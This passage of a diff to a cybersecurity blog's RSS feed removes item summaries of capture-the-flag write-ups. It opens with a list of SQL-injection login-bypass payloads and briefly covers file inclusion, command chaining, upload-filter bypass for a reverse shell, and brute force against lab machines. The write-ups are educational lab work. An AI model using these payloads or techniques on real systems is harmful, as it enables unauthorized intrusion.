-&amp;#39; or &amp;#39;&amp;#39;*&amp;#39;
-&amp;#34;-&amp;#34;
-&amp;#34; &amp;#34;
-&amp;#34;&amp;amp;&amp;#34;
-&amp;#34;^&amp;#34;
-&amp;#34;*&amp;#34;
-&amp;#34; or &amp;#34;&amp;#34;-&amp;#34;
-&amp;#34; or &amp;#34;&amp;#34; &amp;#34;
-&amp;#34; or &amp;#34;&amp;#34;&amp;amp;&amp;#34;
-&amp;#34; or &amp;#34;&amp;#34;^&amp;#34;
-&amp;#34; or &amp;#34;&amp;#34;*&amp;#34;
-or true--
-&amp;#34; or true--
-&amp;#39; or true--
-&amp;#34;) or true--
-&amp;#39;) or true--
-&amp;#39; or &amp;#39;x&amp;#39;=&amp;#39;x
-&amp;#39;) or (&amp;#39;x&amp;#39;)=(&amp;#39;x
-&amp;#39;)) or ((&amp;#39;x&amp;#39;))=((&amp;#39;x
-&amp;#34; or &amp;#34;x&amp;#34;=&amp;#34;x
-&amp;#34;) or (&amp;#34;x&amp;#34;)=(&amp;#34;x
-&amp;#34;)) or ((&amp;#34;x&amp;#34;))=((&amp;#34;x
-or 1=1
-or 1=1--
-or 1=1#
-or 1=1/*
-admin&amp;#39; --
-admin&amp;#39; #
-admin&amp;#39;/*
-admin&amp;#39; or &amp;#39;1&amp;#39;=&amp;#39;1
-admin&amp;#39; or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;--
-admin&amp;#39; or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;#
-admin&amp;#39; or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;/*
-admin&amp;#39;or 1=1 or &amp;#39;&amp;#39;=&amp;#39;
-admin&amp;#39; or 1=1
-admin&amp;#39; or 1=1--
-admin&amp;#39; or 1=1#
-admin&amp;#39; or 1=1/*
-admin&amp;#39;) or (&amp;#39;1&amp;#39;=&amp;#39;1
-admin&amp;#39;) or (&amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;--
-admin&amp;#39;) or (&amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;#
-admin&amp;#39;) or (&amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;/*
-admin&amp;#39;) or &amp;#39;1&amp;#39;=&amp;#39;1
-admin&amp;#39;) or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;--
-admin&amp;#39;) or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;#
-admin&amp;#39;) or &amp;#39;1&amp;#39;=&amp;#39;1&amp;#39;/*
-1234 &amp;#39; AND 1=0 UNION ALL SELECT &amp;#39;admin&amp;#39;, &amp;#39;81dc9bdb52d04dc20036dbd8313ed055
-admin&amp;#34; --
-admin&amp;#34; #
-admin&amp;#34;/*
-admin&amp;#34; or &amp;#34;1&amp;#34;=&amp;#34;1
-admin&amp;#34; or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;--
-admin&amp;#34; or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;#
-admin&amp;#34; or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;/*
-admin&amp;#34;or 1=1 or &amp;#34;&amp;#34;=&amp;#34;
-admin&amp;#34; or 1=1
-admin&amp;#34; or 1=1--
-admin&amp;#34; or 1=1#
-admin&amp;#34; or 1=1/*
-admin&amp;#34;) or (&amp;#34;1&amp;#34;=&amp;#34;1
-admin&amp;#34;) or (&amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;--
-admin&amp;#34;) or (&amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;#
-admin&amp;#34;) or (&amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;/*
-admin&amp;#34;) or &amp;#34;1&amp;#34;=&amp;#34;1
-admin&amp;#34;) or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;--
-admin&amp;#34;) or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;#
-admin&amp;#34;) or &amp;#34;1&amp;#34;=&amp;#34;1&amp;#34;/*
-1234 &amp;#34; AND 1=0 UNION ALL SELECT &amp;#34;admin&amp;#34;, &amp;#34;81dc9bdb52d04dc20036dbd8313ed055
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;and found 2 interesting requests:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260921030429.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-and the second one returned the flag:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260921030448.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I used the response length of the requests to identify any interesting behavior.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>TryHack3M Subscribe</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/tryhack3m-subscribe/</link>
-      <pubDate>Fri, 09 Oct 2026 12:39:30 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/tryhack3m-subscribe/</guid>
-      
-      <description>&lt;h3 id=&#34;part-1---exploitation&#34;&gt;Part 1 - Exploitation&lt;/h3&gt;
-&lt;p&gt;Scanning: some interesting ports open.&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260310074500.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Accessing the HTTP service via Burp Suite and inspecting the site map, we see the following:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260309084231.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s look a little bit at the js folder; that invite function seems interesting:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260309084344.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, so I copied the function and pasted it into a code beautifier, getting this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260309084551.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The original function:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260309084610.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-So the function basically says that if our hostname is not &lt;code&gt;capture3milliobsubcribers.thm&lt;/code&gt; we can&amp;rsquo;t log in, so let&amp;rsquo;s modify that in &lt;code&gt;/etc/hosts&lt;/code&gt;:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260309085351.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, now let&amp;rsquo;s use Inspect Element to modify that field so it redirects us to the domain specified in the function:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260310075144.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, so now just input anything into the invite code field and we should get the invite code:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260310075617.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And boom.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>wonderland</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/wonderland/</link>
-      <pubDate>Fri, 09 Oct 2026 12:38:38 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/wonderland/</guid>
-      
-      <description>&lt;p&gt;Basic nmap scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201121152.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Basic ports open.&lt;br&gt;
-Then I did a gobuster scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201121842.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Interesting, path &lt;code&gt;/r&lt;/code&gt;. That gave me the idea to try every letter in the word &amp;ldquo;rabbit&amp;rdquo; as a path, and found this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201122133.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Interesting.&lt;br&gt;
-I wanted to try another gobuster scan with this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201122215.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing interesting.&lt;br&gt;
-I decided to inspect the page and found this note:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201122341.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Looks like a password for SSH, let&amp;rsquo;s try it:&lt;br&gt;
-alice:HowDothTheLittleCrocodileImproveHisShiningTail&lt;/p&gt;
-&lt;p&gt;And bam bam, we have a shell:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201122752.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Also, there is an interesting Python script there:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201124031.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260201124039.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Looking into the script, there are just some random lines of a poem printed at random—nothing interesting, I think.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>ContainMe</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/containme/</link>
-      <pubDate>Fri, 09 Oct 2026 12:38:12 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/containme/</guid>
-      
-      <description>&lt;p&gt;First scan: the host seemed down, so I had to use the -Pn flag to skip host discovery, and we have some pretty interesting ports open:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215132824.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-After another, longer scan, I found that there are actually two more ports open:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215134544.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215134533.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s check the HTTP page and run a gobuster directory scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215134817.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-From the web interface, we can see that the server is using Apache2; we may exploit this later:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215140821.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The gobuster enumeration is finished and we find some interesting paths; let&amp;rsquo;s access them:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215141111.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Accessing index.php and looking inside the source code, we can see this comment — the first clue:&lt;br&gt;
-This is obviously hinting at passing the path of the file via &lt;code&gt;?path=&lt;/code&gt;, so let&amp;rsquo;s try this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215141447.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And bam, we have access to the filesystem:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260215141655.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we also can execute commands by chaining with &lt;code&gt;?path=;&lt;/code&gt; cool:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>new hire old artifact</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/new-hire-old-artifact/</link>
-      <pubDate>Fri, 09 Oct 2026 12:36:33 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/new-hire-old-artifact/</guid>
-      
-      <description>&lt;p&gt;link : &lt;a href=&#34;https://tryhackme.com/room/newhireoldartifacts&#34;&gt;https://tryhackme.com/room/newhireoldartifacts&lt;/a&gt;&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/xi/xih320ga97wkl1qv6ogl.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-This time we have a Splunk interface, and we have to investigate to find the threat:&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://share.note.sx/files/mm/mmxcsx07nwrqiu4ogj4c.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://share.note.sx/files/cj/cjvjulv54sg5zc9t82pu.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s look a little bit at the data summary:&lt;br&gt;
-Good, single host.&lt;br&gt;
-I adjusted the date range in the filter section, because the description mentions December 2021:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/1q/1qaz6z7eg5g5eob73uil.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;For the first task, I searched with the following query:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/lj/ljpdmpood16m84xt88d0.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And here we have the binary name:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/fk/fk4rvk9kr8vyg0kczmli.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Also the company:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/cs/cs2ss1qabpgdv4qqo2kp.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The next task specifies that it is in the same folder as the first binary, so let&amp;rsquo;s search using that path:&lt;br&gt;
-C:\Users\FINANC~1\AppData\Local\Temp\\
-&lt;img src=&#34;https://share.note.sx/files/c7/c7pvuhkktqgrfiqtkyzd.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Note that I had to search in another location because the previous path was a decoy.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Farewell</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/farewell/</link>
-      <pubDate>Fri, 09 Oct 2026 12:35:50 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/farewell/</guid>
-      
-      <description>&lt;h1 id=&#34;recon&#34;&gt;Recon&lt;/h1&gt;
-&lt;p&gt;Let&amp;rsquo;s start with the basics to see what ports are open.&lt;br&gt;
-Let&amp;rsquo;s scan the ports with nmap and the -sS flag:&lt;br&gt;
--sS means TCP SYN (Half-Open) scan; it is a fast and stealthy scan that scans for TCP SYN.&lt;br&gt;
-&lt;a href=&#34;https://en.wikipedia.org/wiki/Transmission&#34;&gt;https://en.wikipedia.org/wiki/Transmission&lt;/a&gt;_Control_Protocol&lt;br&gt;
-&lt;a href=&#34;https://en.wikipedia.org/wiki/SYN&#34;&gt;https://en.wikipedia.org/wiki/SYN&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260118094415.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Very basic ports open: SSH and HTTPS. Let&amp;rsquo;s check the site:&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260118094453.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing interesting here, just a basic login page:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260118145315.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Apart from that, we can find an interesting banner at the top of the site with some active users; maybe we can try some of them as usernames.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Include</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/include/</link>
-      <pubDate>Fri, 09 Oct 2026 12:35:16 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/include/</guid>
-      
-      <description>&lt;p&gt;Basic scanning at the beginning:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260304085816.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-A lot of ports open; after trying to connect to each of them, I found this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260304091917.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Logging in as guest, we get the following dashboard:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260304092419.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;hr&gt;
-&lt;h3 id=&#34;first-flag&#34;&gt;First flag&lt;/h3&gt;
-&lt;p&gt;In the profile section, I tried to modify some parameters and it works; just like that, we can modify the isAdmin parameter to true:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260304092431.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-As admin, we can view the API dashboard, which gives us some interesting information about the structure of the site and how it manages requests:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260304092642.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-In the admin settings tab, we can modify the banner image:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260306062732.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-This looks like a Local File Inclusion (LFI) vulnerability.&lt;br&gt;
-If we input the two addresses from the API dashboard into admin settings, we get two Base64-encoded responses:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260306063151.png&#34; alt=&#34;&#34;&gt;
- &lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260306063210.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-When we decode those using CyberChef, we get the following (for getAllAdmins):&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Net Sec Challenge</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/net-sec-challenge/</link>
-      <pubDate>Fri, 09 Oct 2026 12:34:41 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/net-sec-challenge/</guid>
-      
-      <description>&lt;h1 id=&#34;introduction&#34;&gt;Introduction&lt;/h1&gt;
-&lt;p&gt;&amp;ldquo;Use this challenge to test your mastery of the skills you have acquired in the Network Security module. All the questions in this challenge can be solved using only &lt;code&gt;nmap&lt;/code&gt;, &lt;code&gt;telnet&lt;/code&gt;, and &lt;code&gt;hydra&lt;/code&gt;.&amp;rdquo;&lt;br&gt;
-Cool, apparently we can solve it using only those tools; let&amp;rsquo;s try this approach.&lt;/p&gt;
-&lt;h3 id=&#34;challenge-questions&#34;&gt;Challenge Questions&lt;/h3&gt;
-&lt;p&gt;Q1: What is the highest port number being open less than 10,000?&lt;br&gt;
-Just run:&lt;br&gt;
-&lt;code&gt;nmap -p 0-10000 $IP&lt;/code&gt;&lt;br&gt;
--p specifies ports between 0 and 10000.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Basic Pentesting</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/basic-pentesting/</link>
-      <pubDate>Fri, 09 Oct 2026 12:34:14 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/basic-pentesting/</guid>
-      
-      <description>&lt;p&gt;I ran nmap and gobuster with:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;sudo nmap $IP -sCV -p-
-
-
-gobuster dir -u http://$IP -w /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;With gobuster, I found the hidden folder:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260323072532.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-In /development there are two .txt files:&lt;br&gt;
-j.txt:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;For J:
-
-I&amp;#39;ve been auditing the contents of /etc/shadow to make sure we don&amp;#39;t have any weak credentials,
-and I was able to crack your hash really easily. You know our password policy, so please follow
-it? Change that password ASAP.
-
--K
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;and dev.txt:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>RootMe</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/rootme/</link>
-      <pubDate>Fri, 09 Oct 2026 12:33:39 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/rootme/</guid>
-      
-      <description>&lt;h3 id=&#34;reconnaissance&#34;&gt;Reconnaissance&lt;/h3&gt;
-&lt;p&gt;Just run:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;sudo nmap $IP -sCV -p-
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;It will give you all the answers needed.&lt;/p&gt;
-&lt;h3 id=&#34;getting-a-shell&#34;&gt;Getting a Shell&lt;/h3&gt;
-&lt;p&gt;This is where it became interesting: in the last step we get a secret folder called &lt;code&gt;panel&lt;/code&gt; where we can upload different files. Cool, we know that this is how we are going to get a reverse shell.&lt;/p&gt;
-&lt;p&gt;But when I try to upload a .php reverse shell, an error message is triggered saying that PHP is not allowed, so we are going to have to bypass this file filter somehow:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260322085809.png&#34; alt=&#34;647&#34;&gt;
-&lt;br&gt;
-Researching ways to bypass this, I found out about polyglot files, which are basically files that can be executed as multiple file formats, like a PNG that is also a PDF. With that in mind, we can create a PNG that is also a PHP file.&lt;br&gt;
-Important to mention: you can also bypass this by intercepting the request using Burp Suite and then changing the file format, but I will not go into that here.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>blog</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/blog/</link>
-      <pubDate>Fri, 09 Oct 2026 12:32:37 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/blog/</guid>
-      
-      <description>&lt;p&gt;OK, so recon:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226022933.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Basic ports open:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226022954.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-A lot of interesting subdomains; even robots.txt is available:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226023052.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226023129.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Interesting:&lt;br&gt;
-Also there is an SMB server open; I checked it, but found nothing interesting there.&lt;/p&gt;
-&lt;p&gt;I had to restart the machine because some of the subdomains weren&amp;rsquo;t available. Cool:&lt;br&gt;
-/wp-admin/&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226025028.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Login page at /wp-admin, cool:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226025322.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I ran wpscan and found some interesting usernames to try on the login page:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;-e vp , vt , u 
-### used to enumerate vulnerable plugins, vulnerable themes, and user ID range
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226025511.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I put those two usernames in a txt file to brute-force their passwords:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260226025647.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>The Hollow Shell</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/the-hollow-shell/</link>
-      <pubDate>Fri, 09 Oct 2026 12:32:05 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/the-hollow-shell/</guid>
-      
-      <description>&lt;p&gt;THM free room.&lt;/p&gt;
-&lt;p&gt;ncat first scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922052203.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Weird service upnp; let&amp;rsquo;s run a larger scan and research the service in the meantime:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922052430.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, so it&amp;rsquo;s some sort of configuration protocol for larger networks:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922052536.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-On the larger scan, we found that there is an HTTP server on port 5000. Let&amp;rsquo;s look this up:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922052611.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we have a login page here, cool:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922054350.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Found this in the source code; log in with those creds:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922054446.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Looks like basic file upload/injection.&lt;br&gt;
-We have to match a certain file type to upload a file; we will need to try some different approaches to bypass this. Let&amp;rsquo;s create a zip from scratch like this:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922062933.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Then add a name (we will need this later):&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922063025.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Now zip it up:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922063039.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s try this one:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922063251.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we need to modify it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922063344.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Just add square brackets for photo.png:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260922063435.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Upload it and we get this address, but this is of no use for us. We need to configure some kind of payload that would give us RCE on the machine.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>anonymous</title>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/writeups/anonymous/</link>
-      <pubDate>Fri, 09 Oct 2026 12:31:28 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/writeups/anonymous/</guid>
       
-      <description>&lt;p&gt;To answer the first two questions, run a basic nmap scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260225133840.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Then let&amp;rsquo;s enumerate the SMB service:&lt;br&gt;
-Note: SMB (Server Message Block) is a communication protocol used to share files, printers, serial ports, and miscellaneous communications.&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260225134257.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, interesting; let&amp;rsquo;s verify those SMB files:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260225134958.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I downloaded those two files and checked them, but found nothing too interesting.&lt;br&gt;
-Let&amp;rsquo;s check FTP now:&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260225135546.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
